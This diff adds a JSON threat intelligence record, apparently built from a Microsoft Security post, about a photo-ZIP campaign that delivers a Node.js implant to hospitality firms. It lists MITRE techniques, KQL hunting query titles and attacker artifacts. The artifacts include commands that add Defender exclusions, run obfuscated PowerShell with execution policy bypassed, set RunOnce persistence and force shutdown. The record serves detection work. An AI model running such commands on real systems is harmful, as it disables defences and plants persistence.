@@ -1,0 +1,228 @@
+{
+ "id": "2026-06-25-microsoft-photo-zip-campaign-targeting-hospitality-industry-delivers",
+ "source": "microsoft",
+ "sourceName": "Microsoft Security",
+ "title": "Photo ZIP campaign targeting hospitality industry delivers Node.js implant for persistent access",
+ "url": "https://www.microsoft.com/en-us/security/blog/2026/06/25/photo-zip-campaign-targeting-hospitality-industry-delivers-node-js-implant-persistent-access/",
+ "published": "2026-06-25",
+ "summary": "Microsoft Threat Intelligence identified an active multi-stage intrusion campaign targeting hospitality organizations in Europe and Asia. The campaign uses photo-themed ZIP archives and fake image shortcut files to deliver a persistent Node.js implant and evade detection.",
+ "techniques": [
+  "T1583.001",
+  "T1583.006",
+  "T1566.002",
+  "T1199",
+  "T1656",
+  "T1204.002",
+  "T1059.001",
+  "T1059.007",
+  "T1027",
+  "T1027.004",
+  "T1036",
+  "T1562.001",
+  "T1547.001",
+  "T1016",
+  "T1571"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "KQL",
+   "title": "Fake image shortcut execution (both LNK naming patterns)",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "AppData\\Local\\Nodejs\\",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "This query detects the Wave 2 attack chain expansion where PowerShell scripts trigger dynamic .NET compilation through csc.exe",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "Defender process exclusions followed by Temp execution",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "This query identifies the campaign's characteristic use of temporary installer files with silent execution flags",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "This query detects creation or modification of Run or RunOnce values pointing to the campaign's persistence locations",
+   "tables": [
+    "DeviceRegistryEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "This query identifies network connections on the campaign's observed C2 ports from suspicious process locations",
+   "tables": [
+    "DeviceNetworkEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "This query detects network connections to the campaign's Wave 2 domain infrastructure",
+   "tables": [
+    "DeviceNetworkEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "This query identifies late-stage post-compromise behavior on hosts already showing earlier campaign indicators",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "This query identifies emails from the campaign's Calendly-associated subdomain with the characteristic display name",
+   "tables": [
+    "EmailEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "redirect token detection in email URLs",
+   "tables": [
+    "EmailEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "Calendly redirect URL phishing detection",
+   "tables": [
+    "EmailEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "This query hunts for all known campaign file hashes across endpoint telemetry",
+   "tables": [
+    "DeviceFileEvents"
+   ]
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -c \"$code = \\\"require('child_process').spawn(process.execPath,",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Script staging and Node.js implant deployment"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -c \"Add-MpPreference -ExclusionProcess \\\"C:\\Users\\[REDACTED]\\AppData\\Local\\Temp\\utramdJQjRMJ.exe\\\"\"",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Defense evasion and payload execution"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\FFXjwKn\\fehqf5oo.exe",
+   "section": "ProgramData relocation and persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\PEIEZlD\\qulcp452eb9.exe",
+   "section": "ProgramData relocation and persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\YXbwfua\\e6kz1ruadskkk.exe",
+   "section": "ProgramData relocation and persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\PsrOqKF\\vl8daccehg.exe",
+   "section": "ProgramData relocation and persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\riloNEK\\s8bpfaee.exe",
+   "section": "ProgramData relocation and persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\JMSVrLU\\choffgpa.exe",
+   "section": "ProgramData relocation and persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\"",
+   "program": "cmd.exe",
+   "section": "ProgramData relocation and persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -ep bypass -c \"$k=[bigint]\\\"2004985473718821432817707887657617\\\";",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Obfuscation evolution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -ep bypass -File $env:TEMP\\eRJGv.ps1\"",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Obfuscation evolution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -ep bypass -c \"$zGjEc0LINYdefj=\\\"25908558764390958596189327204542\\\" -as [bigint];",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Obfuscation evolution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -ep bypass -File $env:TEMP\\.ps1\"",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Obfuscation evolution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -ep bypass -c \"$IcZWdT=100+156;",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Obfuscation evolution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c shutdown -s -t 0",
+   "program": "cmd.exe",
+   "section": "Post-compromise activity"
+  }
+ ]
+}
